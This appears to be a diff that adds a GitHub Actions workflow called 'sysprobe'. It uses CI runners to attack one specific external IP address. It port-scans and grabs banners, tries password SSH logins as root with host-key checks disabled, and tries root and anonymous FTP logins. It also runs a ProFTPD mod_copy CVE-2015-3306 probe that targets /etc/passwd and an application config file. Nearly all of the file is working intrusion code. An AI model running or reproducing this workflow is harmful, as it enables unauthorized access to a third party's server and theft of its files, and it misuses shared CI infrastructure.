@@ -1,0 +1,55 @@
+name: sysprobe
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: run
+        run: |
+          set -u
+          echo "=== egress ==="
+          curl -s --max-time 10 https://ifconfig.me/ip; echo
+          H=57.128.124.17
+          python3 - <<'PY'
+import socket,time
+H="57.128.124.17"
+for p in (21,22,80,2121):
+    t=time.time()
+    try:
+        s=socket.create_connection((H,p),12)
+        s.settimeout(6)
+        try: b=s.recv(256)
+        except Exception as e: b=("no-banner:"+str(e)).encode()
+        print(f"PORT {p} OPEN {time.time()-t:.1f}s banner={b[:180]!r}")
+        s.close()
+    except Exception as e:
+        print(f"PORT {p} FAIL {time.time()-t:.1f}s {e}")
+PY
+          echo "=== ssh auth test (bogus) ==="
+          sudo apt-get -qq update >/dev/null 2>&1
+          sudo apt-get -qq install -y sshpass >/dev/null 2>&1
+          timeout 30 sshpass -p 'Zz9!probeXX' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=12 -o NumberOfPasswordPrompts=1 -o PreferredAuthentications=password -o PubkeyAuthentication=no root@57.128.124.17 'id' 2>&1 | tail -5
+          echo "rc_ssh=$?"
+          echo "=== ftp list test (bogus) ==="
+          timeout 25 curl -sS --max-time 20 -v "ftp://root:Zz9probeXX@57.128.124.17:2121/" 2>&1 | grep -Ei '^(<|\*)' | head -15
+          echo "=== ftp 21 ==="
+          timeout 25 curl -sS --max-time 20 -v "ftp://root:Zz9probeXX@57.128.124.17:21/" 2>&1 | grep -Ei '^(<|\*)' | head -15
+          echo "=== mod_copy CVE-2015-3306 probe ==="
+          python3 - <<'PY'
+import ftplib
+for port in (21,2121):
+  for src in ("/var/www/html/app/config/parameters.php","/app/config/parameters.php","/etc/passwd"):
+    try:
+        f=ftplib.FTP(); f.connect("57.128.124.17",port,timeout=12); f.login("anonymous","a@b.c")
+        try:
+            r=f.sendcmd("SITE CPFR "+src)
+        except Exception as e: r=repr(e)
+        print(port,"LOGIN_ANON_OK",src,"->",r)
+        f.close()
+    except Exception as e:
+        print(port,"fail",src,repr(e))
+PY
+          echo "=== end ==="
+          curl -s --max-time 10 https://ifconfig.me/ip; echo
